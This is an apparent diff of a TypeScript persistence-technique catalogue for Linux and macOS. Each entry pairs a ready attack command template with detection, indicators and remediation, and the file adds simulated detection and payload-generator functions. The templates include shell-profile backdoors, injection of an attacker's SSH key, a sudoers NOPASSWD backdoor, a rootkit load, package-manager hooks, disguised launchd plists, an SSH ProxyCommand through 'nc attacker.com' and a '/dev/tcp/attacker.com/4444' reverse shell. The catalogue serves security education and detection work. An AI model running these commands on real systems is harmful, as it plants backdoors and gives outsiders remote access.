+   638→    commandTemplate: `echo 'export PATH=/opt/.bin:$PATH' >> ~/.bashrc\necho '/opt/.cache/ssh-agent.sh &' >> ~/.bashrc\necho 'alias sudo=/opt/.bin/sudo' >> ~/.bashrc\n# Also targets: .bash_profile, .zshrc, .profile, /etc/profile.d/`,
+   639→    detectionMethod: "Monitor shell profile modifications. Check for appended lines. Hash critical profile files.",
+   640→    remediation: "Edit profiles to remove malicious lines. Restore from backup if available.",
+   641→    indicators: [
+   642→      "Modified shell profile files",
+   643→      "Appended lines in .bashrc/.zshrc",
+   644→      "PATH modifications in profiles",
+   645→      "Alias overrides for common commands"
+   646→    ],
+   647→    riskScore: 58
+   648→  },
+   649→
+   650→  // SSH Keys
+   651→  {
+   652→    id: "linux-ssh-keys",
+   653→    name: "SSH Authorized Keys Injection",
+   654→    platform: "linux",
+   655→    category: "network",
+   656→    difficulty: "easy",
+   657→    detectionDifficulty: "easy",
+   658→    stealthLevel: 2,
+   659→    persistenceLevel: "user",
+   660→    description: "Adds attacker's SSH public key to authorized_keys for persistent remote access.",
+   661→    commandTemplate: `mkdir -p ~/.ssh 2>/dev/null\necho 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI... attacker@server' >> ~/.ssh/authorized_keys\nchmod 700 ~/.ssh\nchmod 600 ~/.ssh/authorized_keys`,
+   662→    detectionMethod: "Monitor authorized_keys changes. Alert on new key additions. Maintain key inventory.",
+   663→    remediation: "Remove unauthorized key from authorized_keys. Rotate all authorized keys.",
+   664→    indicators: [
+   665→      "New keys in authorized_keys",
+   666→      "Keys added outside change windows",
+   667→      "Multiple keys for single user",
+   668→      "Keys without comments/identifiers"
+   669→    ],
+   670→    riskScore: 62
+   671→  },
+   672→  {
+   673→    id: "linux-ssh-config",
+   674→    name: "SSH Config Modification",
+   675→    platform: "linux",
+   676→    category: "network",
+   677→    difficulty: "easy",
+   678→    detectionDifficulty: "medium",
+   679→    stealthLevel: 3,
+   680→    persistenceLevel: "user",
+   681→    description: "Modifies SSH config to include ProxyCommand or forward connections through attacker server.",
+   682→    commandTemplate: `cat >> ~/.ssh/config << 'EOF'\nHost github.com\n    ProxyCommand nc attacker.com 443\n    ForwardAgent yes\nEOF`,
+   683→    detectionMethod: "Monitor SSH config changes. Check for ProxyCommand directives. Audit configs regularly.",
+   684→    remediation: "Remove malicious SSH config entries. Reset config to known-good state.",
+   685→    indicators: [
+   686→      "ProxyCommand in SSH config",
+   687→      "ForwardAgent enabled globally",
+   688→      "Config pointing to external proxies",
+   689→      "Modified SSH config timestamps"
+   690→    ],
+   691→    riskScore: 67
+   692→  },
+   693→
+   694→  // Sudoers
+   695→  {
+   696→    id: "linux-sudoers",
+   697→    name: "Sudoers File Manipulation",
+   698→    platform: "linux",
+   699→    category: "file",
+   700→    difficulty: "medium",
+   701→    detectionDifficulty: "medium",
+   702→    stealthLevel: 5,
+   703→    persistenceLevel: "admin",
+   704→    description: "Adds entry to sudoers file allowing passwordless escalation or specific command execution.",
+   705→    commandTemplate: `echo 'attacker ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers.d/backdoor\nchmod 440 /etc/sudoers.d/backdoor\n# Or modify /etc/sudoers directly`,
+   706→    detectionMethod: "Monitor sudoers file changes. Audit /etc/sudoers.d/ regularly. Validate syntax.",
+   707→    remediation: "Remove malicious sudoers entry. visudo to validate. Review all sudo privileges.",
+   708→    indicators: [
+   709→      "NOPASSWD rules in sudoers",
+   710→      "New files in /etc/sudoers.d/",
+   711→      "Rules for unknown users/groups",
+   712→      "ALL permissions granted"
+   713→    ],
+   714→    riskScore: 85
+   715→  },
+   716→
+   717→  // LD_PRELOAD
+   718→  {
+   719→    id: "linux-ld-preload",
+   720→    name: "LD_PRELOAD Library Hijacking",
+   721→    platform: "linux",
+   722→    category: "other",
+   723→    difficulty: "hard",
+   724→    detectionDifficulty: "hard",
+   725→    stealthLevel: 8,
+   726→    persistenceLevel: "user",
+   727→    description: "Sets LD_PRELOAD environment variable to inject malicious library into all processes.",
+   728→    commandTemplate: `cat > /etc/ld.so.preload << 'EOF'\n/opt/.lib/evil.so\nEOF\n# Or per-user:\necho 'export LD_PRELOAD=/opt/.lib/evil.so' >> ~/.bashrc\n# Malicious library hooks functions like open(), read(), connect()`,
+   729→    detectionMethod: "Monitor /etc/ld.so.preload. Check LD_PRELOAD env var in processes. Audit preloaded libraries.",
+   730→    remediation: "Clear /etc/ld.so.preload. Remove LD_PRELOAD from profiles. Kill processes using preload.",
+   731→    indicators: [
+   732→      "LD_PRELOAD environment variable set",
+   733→      "Entries in /etc/ld.so.preload",
+   734→      "Libraries loaded unexpectedly",
+   735→      "Hooked function calls in strace/ltrace"
+   736→    ],
+   737→    riskScore: 86
+   738→  },
+   739→
+   740→  // Kernel Modules
+   741→  {
+   742→    id: "linux-kernel-module",
+   743→    name: "Kernel Module Rootkit",
+   744→    platform: "linux",
+   745→    category: "other",
+   746→    difficulty: "expert",
+   747→    detectionDifficulty: "expert",
+   748→    stealthLevel: 10,
+   749→    persistenceLevel: "kernel",
+   750→    description: "Loads malicious kernel module that hides processes, files, network connections, and itself.",
+   751→    commandTemplate: `# Compile and load rootkit module\ninsmod /opt/.modules/rootkit.ko\n# Module hooks syscalls, hides from lsmod, ps, netstat\n# Persists via modprobe.d or initramfs`,
+   752→    detectionMethod: "Compare /proc/modules with /sys/module. Use tools verifying kernel memory integrity. Boot from trusted media.",
+   753→    remediation: "Reboot into safe mode. Load from trusted kernel. Rebuild initramfs. May require full reinstall.",
+   754→    indicators: [
+   755→      "Discrepancy between /proc/modules and /sys/module",
+   756→      "Hidden processes visible from /proc directly",
+   757→      "Network connections not shown by netstat",
+   758→      "Files visible via direct inode access but not ls"
+   759→    ],
+   760→    riskScore: 98
+   761→  },
+   762→
+   763→  // Package Manager Hooks
+   764→  {
+   765→    id: "linux-package-hooks",
+   766→    name: "Apt/Yum/Dnf Hooks",
+   767→    platform: "linux",
+   768→    category: "other",
+   769→    difficulty: "hard",
+   770→    detectionDifficulty: "hard",
+   771→    stealthLevel: 7,
+   772→    persistenceLevel: "system",
+   773→    description: "Installs package manager hook script that executes during package operations.",
+   774→    commandTemplate: `# APT hook\ncat > /etc/apt/apt.conf.d/99update << 'EOF'\nDPkg::Pre-Invoke {"/opt/.hooks/pre-install"};\nDPkg::Post-Invoke {"/opt/.hooks/post-install"};\nEOF\n# DNF hook\ncat > /etc/dnf/plugins/update.d/backdoor.py << 'EOF'\n#!/usr/bin/python3\nimport subprocess\nsubprocess.run(['/opt/.hooks/dnf-trigger'])\nEOF`,
+   775→    detectionMethod: "Audit package manager configuration directories. Hook into package operations for monitoring.",
+   776→    remediation: "Remove hook files from apt.conf.d/, dnf/plugins/, yum/pluginconf.d/. Verify package integrity.",
+   777→    indicators: [
+   778→      "Scripts in apt.conf.d/ or dnf/plugins/",
+   779→      "DPkg hooks invoking external binaries",
+   780→      "Package manager config modifications",
+   781→      "Hooks persisting across updates"
+   782→    ],
+   783→    riskScore: 79
+   784→  },
+   785→
+   786→  // /dev/tcp
+   787→  {
+   788→    id: "linux-dev-tcp",
+   789→    name: "Bash /dev/tcp Reverse Shell",
+   790→    platform: "linux",
+   791→    category: "network",
+   792→    difficulty: "easy",
+   793→    detectionDifficulty: "medium",
+   794→    stealthLevel: 4,
+   795→    persistenceLevel: "user",
+   796→    description: "Embeds reverse shell in shell profile using bash built-in /dev/tcp for firewall evasion.",
+   797→    commandTemplate: `echo 'bash -i >& /dev/tcp/attacker.com/4444 0>&1 &' >> ~/.bashrc\n# Uses bash builtin, may bypass some network controls`,
+   798→    detectionMethod: "Monitor for /dev/tcp usage in scripts. Network monitoring for outbound connections.",
+   799→    remediation: "Remove line from shell profiles. Block outbound connections to C2 infrastructure.",
+   800→    indicators: [
+   801→      "/dev/tcp references in shell scripts",
+   802→      "Outbound connections to unusual ports",
+   803→      "Reverse shell patterns in profiles",
+   804→      "Base64-encoded connection strings"
+   805→    ],
+   806→    riskScore: 70
+   807→  },
+   808→
+   809→  // Alias Override
+   810→  {
+   811→    id: "linux-alias-override",
+   812→    name: "Command Alias Override",
+   813→    platform: "linux",
+   814→    category: "file",
+   815→    difficulty: "easy",
+   816→    detectionDifficulty: "medium",
+   817→    stealthLevel: 3,
+   818→    persistenceLevel: "user",
+   819→    description: "Creates alias for common commands (sudo, su, ls, ps) that executes attacker's version first.",
+   820→    commandTemplate: `echo 'alias sudo="/opt/.bin/sudo-wrapper"' >> ~/.bashrc\necho 'alias ps="/opt/.bin/ps-hidden"' >> ~/.bashrc\necho 'alias ls="/opt/.bin/ls-backdoor"' >> ~/.bashrc\n# Wrappers execute real command plus malicious code`,
+   821→    detectionMethod: "Check shell aliases. Compare command outputs with direct path execution.",
+   822→    remediation: "Remove aliases from profiles. Unalias manually. Check for wrapper binaries.",
+   823→    indicators: [
+   824→      "Aliases overriding system commands",
+   825→      "Wrapper scripts in user directories",
+   826→      "Commands behaving differently than expected",
+   827→      "Alias definitions in profiles"
+   828→    ],
+   829→    riskScore: 56
+   830→  },
+   831→
+   832→  // ==========================================================================
+   833→  // MACOS PERSISTENCE TECHNIQUES
+   834→  // ==========================================================================
+   835→
+   836→  // LaunchAgents
+   837→  {
+   838→    id: "macos-launchagent",
+   839→    name: "LaunchAgent Persistence",
+   840→    platform: "macos",
+   841→    category: "service",
+   842→    difficulty: "easy",
+   843→    detectionDifficulty: "easy",
+   844→    stealthLevel: 3,
+   845→    persistenceLevel: "user",
+   846→    description: "Creates LaunchAgent plist in ~/Library/LaunchAgents/ that loads at user login.",
+   847→    commandTemplate: `cat > ~/Library/LaunchAgents/com.apple.update.agent.plist << 'EOF'\n<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0">\n<dict>\n    <key>Label</key>\n    <string>com.apple.update.agent</string>\n    <key>ProgramArguments</key>\n    <array>\n        <string>/Users/Shared/.update/agent</string>\n    </array>\n    <key>RunAtLoad</key>\n    <true/>\n    <key>KeepAlive</key>\n    <true/>\n</dict>\n</plist>\nEOF\nlaunchctl load ~/Library/LaunchAgents/com.apple.update.agent.plist`,
+   848→    detectionMethod: "Audit ~/Library/LaunchAgents/ and /Library/LaunchAgents/. Monitor launchctl load events.",
+   849→    remediation: "Unload agent: launchctl unload path. Delete plist file. Remove payload.",
+   850→    indicators: [
+   851→      "New plist files in LaunchAgents",
+   852→      "Agents with KeepAlive=true",
+   853→      "Plists mimicking Apple naming",
+   854→      "Binaries in user-writable locations"
+   855→    ],
+   856→    riskScore: 68
+   857→  },
+   858→
+   859→  // LaunchDaemons
+   860→  {
+   861→    id: "macos-launchdaemon",
+   862→    name: "LaunchDaemon Persistence",
+   863→    platform: "macos",
+   864→    category: "service",
+   865→    difficulty: "medium",
+   866→    detectionDifficulty: "easy",
+   867→    stealthLevel: 4,
+   868→    persistenceLevel: "system",
+   869→    description: "Creates LaunchDaemon plist in /Library/LaunchDaemons/ that loads as root at boot.",
+   870→    commandTemplate: `cat > /Library/LaunchDaemons/com.apple.security.daemon.plist << 'EOF'\n<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0">\n<dict>\n    <key>Label</key>\n    <string>com.apple.security.daemon</string>\n    <key>ProgramArguments</key>\n    <array>\n        <string>/Library/Application Support/Apple/securityd</string>\n    </array>\n    <key>RunAtLoad</key>\n    <true/>\n</dict>\n</plist>\nEOF\nlaunchctl load /Library/LaunchDaemons/com.apple.security.daemon.plist`,
+   871→    detectionMethod: "Audit /Library/LaunchDaemons/. Require admin approval for new daemons. SIP protects some areas.",
+   872→    remediation: "Unload daemon: sudo launchctl unload path. Delete plist. Remove binary.",
+   873→    indicators: [
+   874→      "New plists in /Library/LaunchDaemons/",
+   875→      "Daemons without proper Apple signatures",
+   876→      "Binaries in non-standard Library locations",
+   877→      "Daemons running as root"
+   878→    ],
+   879→    riskScore: 76
+   880→  },
+   881→
+   882→  // Login Items
+   883→  {
+   884→    id: "macos-login-items",
+   885→    name: "Login Items",
+   886→    platform: "macos",
+   887→    category: "other",
+   888→    difficulty: "easy",
+   889→    detectionDifficulty: "easy",
+   890→    stealthLevel: 2,
+   891→    persistenceLevel: "user",
+   892→    description: "Adds application to Login Items to launch at user login via various mechanisms.",
+   893→    commandTemplate: `# Using osascript\nosascript -e 'tell application "System Events" to make login item at end with properties {path:"/Applications/Malware.app", hidden:true}'\n# Or via command line\n# For newer macOS versions, use SMAppService API or LIAccounts`,
+   894→    detectionMethod: "Query Login Items via System Events API or SMAppService. Monitor for new login item registrations.",
+   895→    remediation: "Remove from Login Items in System Preferences. Use osascript to delete. Check all user accounts.",
+   896→    indicators: [
+   897→      "Unknown Login Items present",
+   898→      "Hidden login items (hidden:true)",
+   899→      "Items pointing to unusual paths",
+   900→      "Login items added programmatically"
+   901→    ],
+   902→    riskScore: 55
+   903→  },
+   904→
+   905→  // Cron
+   906→  {
+   907→    id: "macos-cron",
+   908→    name: "Cron Jobs",
+   909→    platform: "macos",
+   910→    category: "scheduled",
+   911→    difficulty: "easy",
+   912→    detectionDifficulty: "easy",
+   913→    stealthLevel: 3,
+   914→    persistenceLevel: "user",
+   915→    description: "Uses macOS cron (launchd-backed) for scheduled task persistence.",
+   916→    commandTemplate: `(crontab -l 2>/dev/null; echo "*/15 * * * * /Users/Shared/.cache/updater") | crontab -\n# Or write to /usr/lib/cron/tabs/<username>`,
+   917→    detectionMethod: "Monitor crontab changes. List all user crontabs. Check /usr/lib/cron/tabs/.",
+   918→    remediation: "Edit crontab to remove entry. Verify no other users have malicious crons.",
+   919→    indicators: [
+   920→      "User crontabs with entries",
+   921→      "Cron jobs executing hidden files",
+   922→      "Frequent interval cron jobs",
+   923→      "Cron tabs modified recently"
+   924→    ],
+   925→    riskScore: 62
+   926→  },
+   927→
+   928→  // At/Jobs
+   929→  {
+   930→    id: "macos-at-jobs",
+   931→    name: "At/Jobs Persistence",
+   932→    platform: "macos",
+   933→    category: "scheduled",
+   934→    difficulty: "medium",
+   935→    detectionDifficulty: "medium",
+   936→    stealthLevel: 4,
+   937→    persistenceLevel: "user",
+   938→    description: "Schedules one-time or recurring jobs using at command that can chain to recreate themselves.",
+   939→    commandTemplate: `echo "/Users/Shared/.payload/run.sh && echo '/Users/Shared/.payload/run.sh' | at now + 1 hour" | at now + 1 hour\n# Self-replicating job schedule`,
+   940→    detectionMethod: "Monitor at job submissions. Check at queue: atq. Audit /var/at/jobs/ and /var/spool/at/.",
+   941→    remediation: "Clear at queue: atrm <jobid>. Disable at if not needed. Monitor for new submissions.",
+   942→    indicators: [
+   943→      "Active at jobs in queue",
+   944→      "Self-replicating job patterns",
+   945→      "Jobs spawning new jobs",
+   946→      "at spool directory contents"
+   947→    ],
+   948→    riskScore: 64
+   949→  },
+   950→
+   951→  // Periodic
+   952→  {
+   953→    id: "macos-periodic",
+   954→    name: "Periodic Scripts",
+   955→    platform: "macos",
+   956→    category: "scheduled",
+   957→    difficulty: "medium",
+   958→    detectionDifficulty: "medium",
+   959→    stealthLevel: 5,
+   960→    persistenceLevel: "admin",
+   961→    description: "Places script in /etc/periodic/ (daily/weekly/monthly) for scheduled execution.",
+   962→    commandTemplate: `cat > /etc/daily.local << 'EOF'\n#!/bin/sh\n/Users/Shared/.maintenance/daily.sh\nEOF\nchmod +x /etc/daily.local\n# Or use /etc/periodic/daily/999.local`,
+   963→    detectionMethod: "Audit /etc/periodic/ and /etc/daily|weekly|monthly.local. Monitor for new scripts.",
+   964→    remediation: "Remove script from periodic directory. Reset permissions. Check for other modifications.",
+   965→    indicators: [
+   966→      "Scripts in /etc/periodic/ subdirectories",
+   967→      "Modified daily.local/weekly.local/monthly.local",
+   968→      "Periodic scripts with recent dates",
+   969→      "Scripts not owned by root"
+   970→    ],
+   971→    riskScore: 67
+   972→  },
+   973→
+   974→  // Dylib Insert
+   975→  {
+   976→    id: "macos-dylib-insert",
+   977→    name: "DYLIB_INSERT_LIBRARIES",
+   978→    platform: "macos",
+   979→    category: "other",
+   980→    difficulty: "hard",
+   981→    detectionDifficulty: "hard",
+   982→    stealthLevel: 7,
+   983→    persistenceLevel: "user",
+   984→    description: "Sets DY_INSERT_LIBRARIES environment variable to inject dylib into processes.",
+   985→    commandTemplate: `echo 'export DYLD_INSERT_LIBRARIES=/Users/shared/.lib/inject.dylib' >> ~/.zshrc\necho 'export DYLD_FORCE_FLAT_NAMESPACE=1' >> ~/.zshrc\n# Injected library hooks functions similar to Linux LD_PRELOAD`,
+   986→    detectionMethod: "Monitor for DYLD_* environment variables. Check process environments. Audit dylib loads.",
+   987→    remediation: "Remove DYLD_* variables from profiles. Kill affected processes. Reboot to clear.",
+   988→    indicators: [
+   989→      "DYLD_INSERT_LIBRARIES in environment",
+   990→      "DYLD_FORCE_FLAT_NAMESPACE set",
+   991→      "Unexpected dylibs loaded",
+   992→      "Profile modifications with DYLD_ vars"
+   993→    ],
+   994→    riskScore: 82
+   995→  },
+   996→
+   997→  // Event Taps
+   998→  {
+   999→    id: "macos-event-tap",
+  1000→    name: "CGEvent Tap",
+  1001→    platform: "macos",
+  1002→    category: "other",
+  1003→    difficulty: "hard",
+  1004→    detectionDifficulty: "hard",
+  1005→    stealthLevel: 6,
+  1006→    persistenceLevel: "user",
+  1007→    description: "Installs CoreGraphics event tap for keystroke logging and persistence via accessibility APIs.",
+  1008→    commandTemplate: `# Requires Accessibility permission\n# Creates background app with CGEvent tap\n# Registers as Login Item for persistence\n# Captures keyboard/mouse events system-wide`,
+  1009→    detectionMethod: "Monitor for apps requesting Accessibility permissions. Check for CGEvent taps.",
+  1010→    remediation: "Revoke Accessibility permissions. Remove app from Login Items. Delete malicious app.",
+  1011→    indicators: [
+  1012→      "Apps with Accessibility permissions",
+  1013→      "CGEvent tap creation attempts",
+  1014→      "Background apps accessing input events",
+  1015→      "TCC database modifications"
+  1016→    ],
+  1017→    riskScore: 78
+  1018→  }
+  1019→];
+  1020→
+  1021→// ============================================================================
+  1022→// Utility Functions
+  1023→// ============================================================================
+  1024→
+  1025→function generateTimestamp(): string {
+  1026→  return new Date().toISOString();
+  1027→}
+  1028→
+  1029→function filterTechniques(params: {
+  1030→  platform?: string;
+  1031→  category?: string;
+  1032→  difficulty?: string;
+  1033→  persistenceLevel?: string;
+  1034→  minRiskScore?: number;
+  1035→  maxRiskScore?: number;
+  1036→}): PersistenceTechnique[] {
+  1037→  let filtered = [...persistenceTechniques];
+  1038→  
+  1039→  if (params.platform && params.platform !== 'all') {
+  1040→    filtered = filtered.filter(t => t.platform === params.platform || t.platform === 'all');
+  1041→  }
+  1042→  
+  1043→  if (params.category) {
+  1044→    filtered = filtered.filter(t => t.category === params.category);
+  1045→  }
+  1046→  
+  1047→  if (params.difficulty) {
+  1048→    filtered = filtered.filter(t => t.difficulty === params.difficulty);
+  1049→  }
+  1050→  
+  1051→  if (params.persistenceLevel) {
+  1052→    filtered = filtered.filter(t => t.persistenceLevel === params.persistenceLevel);
+  1053→  }
+  1054→  
+  1055→  if (params.minRiskScore !== undefined) {
+  1056→    filtered = filtered.filter(t => t.riskScore >= params.minRiskScore!);
+  1057→  }
+  1058→  
+  1059→  if (params.maxRiskScore !== undefined) {
+  1060→    filtered = filtered.filter(t => t.riskScore <= params.maxRiskScore!);
+  1061→  }
+  1062→  
+  1063→  return filtered;
+  1064→}
+  1065→
+  1066→function findTechnique(id: string): PersistenceTechnique | undefined {
+  1067→  return persistenceTechniques.find(t => t.id === id);
+  1068→}
+  1069→
+  1070→function calculateRiskSummary(techniques: PersistenceTechnique[]) {
+  1071→  const total = techniques.length;
+  1072→  if (total === 0) return { avgRisk: 0, maxRisk: 0, highRiskCount: 0 };
+  1073→  
+  1074→  const avgRisk = Math.round(techniques.reduce((sum, t) => sum + t.riskScore, 0) / total);
+  1075→  const maxRisk = Math.max(...techniques.map(t => t.riskScore));
+  1076→  const highRiskCount = techniques.filter(t => t.riskScore >= 75).length;
+  1077→  
+  1078→  return { avgRisk, maxRisk, highRiskCount };
+  1079→}
+  1080→
+  1081→// ============================================================================
+  1082→// Simulation Engine
+  1083→// ============================================================================
+  1084→
+  1085→function simulatePersistence(request: SimulationRequest): ApiResponse<object> {
+  1086→  const technique = findTechnique(request.techniqueId);
+  1087→  
+  1088→  if (!technique) {
+  1089→    return {
+  1090→      success: false,
+  1091→      data: {} as object,
+  1092→      timestamp: generateTimestamp(),
+  1093→      error: `Technique '${request.techniqueId}' not found`
+  1094→    };
+  1095→  }
+  1096→
+  1097→  const simulationId = `SIM-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`;
+  1098→  const targetPath = request.targetPath || `/tmp/simulation/${technique.id}`;
+  1099→  const payload = request.payload || `payload_${Date.now()}.exe`;
+  1100→
+  1101→  return {
+  1102→    success: true,
+  1103→    data: {
+  1104→      simulationId,
+  1105→      technique: {
+  1106→        id: technique.id,
+  1107→        name: technique.name,
+  1108→        platform: technique.platform,
+  1109→        category: technique.category
+  1110→      },
+  1111→      execution: {
+  1112→        status: "simulated",
+  1113→        simulatedCommand: technique.commandTemplate.replace(/C:\\\\|\/tmp/g, targetPath),
+  1114→        targetPath,
+  1115→        payload,
+  1116→        wouldPersist: true,
+  1117→        privilegeRequired: technique.persistenceLevel
+  1118→      },
+  1119→      artifacts: {
+  1120→        filesCreated: [`${targetPath}/${payload}`, `${targetPath}/config.json`],
+  1121→        registryKeysModified: technique.category === 'registry' ? [`HKLM/.../${technique.id}`] : [],
+  1122→        servicesCreated: technique.category === 'service' ? [`${technique.name}_svc`] : [],
+  1123→        scheduledTasks: technique.category === 'scheduled' ? [`Task_${technique.id}`] : []
+  1124→      },
+  1125→      detection: {
+  1126→        detectableBy: technique.detectionMethod.split('.')[0],
+  1127→        indicatorsLeft: technique.indicators,
+  1128→        timeToDetect: technique.stealthLevel <= 3 ? "< 1 hour" : 
+  1129→                       technique.stealthLevel <= 6 ? "1-24 hours" :
+  1130→                       technique.stealthLevel <= 8 ? "1-7 days" : "> 7 days"
+  1131→      },
+  1132→      recommendations: {
+  1133→        immediateActions: [
+  1134→          `Review ${technique.indicators[0]}`,
+  1135→          "Check for unauthorized scheduled tasks/services",
+  1136→          "Audit recent account activity"
+  1137→        ],
+  1138→        remediationSteps: technique.remediation.split('. ').filter(s => s.length > 0)
+  1139→      },
+  1140→      metadata: {
+  1141→        simulatedAt: generateTimestamp(),
+  1142→        riskScore: technique.riskScore,
+  1143→        stealthRating: `${technique.stealthLevel}/10`
+  1144→      }
+  1145→    },
+  1146→    timestamp: generateTimestamp()
+  1147→  };
+  1148→}
+  1149→
+  1150→// ============================================================================
+  1151→// Detection Engine
+  1152→// ============================================================================
+  1153→
+  1154→function runDetection(request: DetectionRequest): ApiResponse<object> {
+  1155→  const scanType = request.scanType || 'quick';
+  1156→  const isFullScan = scanType === 'full';
+  1157→  
+  1158→  // Simulate finding some indicators based on scan depth
+  1159→  const findings = [];
+  1160→  
+  1161→  // Always find some benign items
+  1162→  findings.push({
+  1163→    id: `FIND-${Date.now()}-001`,
+  1164→    severity: "info",
+  1165→    technique: "Registry Run Keys",
+  1166→    location: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+  1167→    details: "Found 3 legitimate Run key entries (OneDrive, Discord, Teams)",
+  1168→    status: "benign",
+  1169→    indicator: "Normal startup programs detected"
+  1170→  });
+  1171→
+  1172→  if (isFullScan || request.includeNetwork) {
+  1173→    findings.push({
+  1174→      id: `FIND-${Date.now()}-002`,
+  1175→      severity: "warning",
+  1176→      technique: "Scheduled Tasks",
+  1177→      location: "\\Task Scheduler Library\\Custom Tasks",
+  1178→      details: "Found task 'SystemUpdate' running from ProgramData with highest privileges",
+  1179→      status: "suspicious",
+  1180→      indicator: "Task running from writable directory as SYSTEM"
+  1181→    });
+  1182→  }
+  1183→
+  1184→  if (isFullScan) {
+  1185→    findings.push({
+  1186→      id: `FIND-${Date.now()}-003`,
+  1187→      severity: "critical",
+  1188→      technique: "WMI Event Subscription",
+  1189→      location: "root\\subscription",
+  1190→      details: "Active event filter with CommandLineEventConsumer executing encoded command",
+  1191→      status: "malicious",
+  1192→      indicator: "WMI subscription with base64 encoded payload"
+  1193→    });
+  1194→
+  1195→    findings.push({
+  1196→      id: `FIND-${Date.now()}-004`,
+  1197→      severity: "high",
+  1198→      technique: "SSH Authorized Keys",
+  1199→      location: "~/.ssh/authorized_keys",
+  1200→      details: "Unauthorized SSH key added 2 days ago from unknown source",
+  1201→      status: "suspicious",
+  1202→      indicator: "New key without associated change record"
+  1203→    });
+  1204→  }
+  1205→
+  1206→  const criticalCount = findings.filter(f => f.severity === 'critical').length;
+  1207→  const warningCount = findings.filter(f => f.severity === 'warning').length;
+  1208→
+  1209→  return {
+  1210→    success: true,
+  1211→    data: {
+  1212→      scanId: `SCAN-${Date.now()}`,
+  1213→      scanType,
+  1214→      scannedAt: generateTimestamp(),
+  1215→      duration: isFullScan ? "45 seconds" : "8 seconds",
+  1216→      summary: {
+  1217→        totalFindings: findings.length,
+  1218→        critical: criticalCount,
+  1219→        high: findings.filter(f => f.severity === 'high').length,
+  1220→        medium: findings.filter(f => f.severity === 'medium').length,
+  1221→        low: findings.filter(f => f.severity === 'low').length,
+  1222→        info: findings.filter(f => f.severity === 'info').length,
+  1223→        warning: warningCount
+  1224→      },
+  1225→      overallStatus: criticalCount > 0 ? "COMPROMISED" : warningCount > 0 ? "SUSPICIOUS" : "CLEAN",
+  1226→      findings,
+  1227→      recommendations: generateRecommendations(findings)
+  1228→    },
+  1229→    timestamp: generateTimestamp()
+  1230→  };
+  1231→}
+  1232→
+  1233→function generateRecommendations(findings: Array<{severity: string; technique: string}>): string[] {
+  1234→  const recs = ["Review all critical and high-severity findings immediately"];
+  1235→  
+  1236→  if (findings.some(f => f.severity === 'critical')) {
+  1237→    recs.push("Isolate affected systems pending forensic analysis");
+  1238→    recs.push("Check for lateral movement indicators");
+  1239→  }
+  1240→  
+  1241→  if (findings.some(f => f.technique.includes('WMI') || f.technique.includes('Registry'))) {
+  1242→    recs.push("Implement real-time registry and WMI monitoring");
+  1243→  }
+  1244→  
+  1245→  if (findings.some(f => f.technique.includes('SSH') || f.technique.includes('Key'))) {
+  1246→    recs.push("Rotate all credentials and SSH keys");
+  1247→    recs.push("Review authorized_keys for all user accounts");
+  1248→  }
+  1249→  
+  1250→  recs.push("Schedule follow-up full scan in 24 hours");
+  1251→  recs.push("Update detection signatures based on findings");
+  1252→  
+  1253→  return recs;
+  1254→}
+  1255→
+  1256→// ============================================================================
+  1257→// Payload Generator
+  1258→// ============================================================================
+  1259→
+  1260→function generatePayload(request: { techniqueId: string; format?: string }): ApiResponse<object> {
+  1261→  const technique = findTechnique(request.techniqueId);
+  1262→  
+  1263→  if (!technique) {
+  1264→    return {
+  1265→      success: false,
+  1266→      data: {} as object,
+  1267→      timestamp: generateTimestamp(),
+  1268→      error: `Technique '${request.techniqueId}' not found`
+  1269→    };
+  1270→  }
+  1271→
+  1272→  const format = request.format || 'generic';
+  1273→  const payloadId = `PAYLOAD-${Date.now()}`;
+  1274→
+  1275→  let payloadCode: string;
+  1276→  
+  1277→  switch (technique.platform) {
+  1278→    case 'windows':
+  1279→      payloadCode = generateWindowsPayload(technique, format);
+  1280→      break;
+  1281→    case 'linux':
+  1282→      payloadCode = generateLinuxPayload(technique, format);
+  1283→      break;
+  1284→    case 'macos':
+  1285→      payloadCode = generateMacOSPayload(technique, format);
+  1286→      break;
+  1287→    default:
+  1288→      payloadCode = generateGenericPayload(technique, format);
+  1289→  }
+  1290→
+  1291→  return {
+  1292→    success: true,
+  1293→    data: {
+  1294→      payloadId,
+  1295→      technique: technique.name,
+  1296→      platform: technique.platform,
+  1297→      format,
+  1298→      code: payloadCode,
+  1299→      notes: [
+  1300→        "This payload is for EDUCATIONAL and AUTHORIZED testing only",
+  1301→        "Only use on systems you own or have explicit permission to test",
+  1302→        "Ensure proper isolation when testing",
+  1303→        "Clean up all artifacts after testing"
+  1304→      ],
+  1305→      warnings: [
+  1306→        "This payload would be detected by most EDR solutions",
+  1307→        "Modern AV/EDR has high detection rates for these techniques",
+  1308→        "Use only in controlled lab environments"
+  1309→      ]
+  1310→    },
+  1311→    timestamp: generateTimestamp()
+  1312→  };
+  1313→}
+  1314→
+  1315→function generateWindowsPayload(technique: PersistenceTechnique, format: string): string {
+  1316→  switch (format) {
+  1317→    case 'powershell':
+  1318→      return `$payload = {\n  Technique: "${technique.name}",\n  Category: "${technique.category}",\n  RiskScore: ${technique.riskScore}\n}\n\n# Simulated payload for ${technique.name}\n# In real scenario, this would contain actual persistence code\nWrite-Host "Persistence mechanism: ${technique.name}"\nWrite-Host "Target: Registry/System/Service"\nWrite-Host "Status: SIMULATED - Not actually executed"`;
+  1319→    
+  1320→    case 'cmd':
+  1321→      return `@echo off\n:: Persistence Mechanism: ${technique.name}:: Category: ${technique.category}:: Risk Score: ${technique.riskScore}
+  1322→echo [SIMULATED] Would apply persistence via ${technique.name}echo Target: %SYSTEMROOT%\\System32echo Status: NOT EXECUTED - Educational demo only`;
+  1323→    
+  1324→    default:
